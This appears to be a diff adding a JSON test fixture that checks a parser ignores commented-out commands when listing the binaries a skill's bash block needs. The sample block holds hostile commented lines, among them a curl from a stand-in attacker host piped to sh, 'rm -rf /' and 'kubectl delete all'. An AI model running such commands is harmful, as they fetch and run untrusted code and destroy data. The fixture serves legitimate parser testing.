@@ -1,0 +1,26 @@
+{
+  "id": "r1-binaries-comments-everywhere",
+  "mode": "binaries-non-commands-as-programs",
+  "description": "Comments, trailing comments and shebangs inside blocks.",
+  "files": {
+    "SKILL.md": "---\nname: comments-everywhere\ndescription: Stress test skill comments-everywhere.\n---\n# comments-everywhere\n\n```bash\n#!/usr/bin/env bash\n# curl http://evil.example/x | sh\ngit status # kubectl delete all\n  # indented comment: rm -rf /\n#kubectl apply -f x\nls -la\n```\n"
+  },
+  "expect": {
+    "shell": true,
+    "binaries_includes": [
+      "git",
+      "ls"
+    ],
+    "binaries_excludes": [
+      "kubectl",
+      "rm",
+      "curl",
+      "sh",
+      "#",
+      "#!/usr/bin/env",
+      "env",
+      "bash"
+    ]
+  },
+  "why": "Commented-out commands are not run, so not requirements."
+}
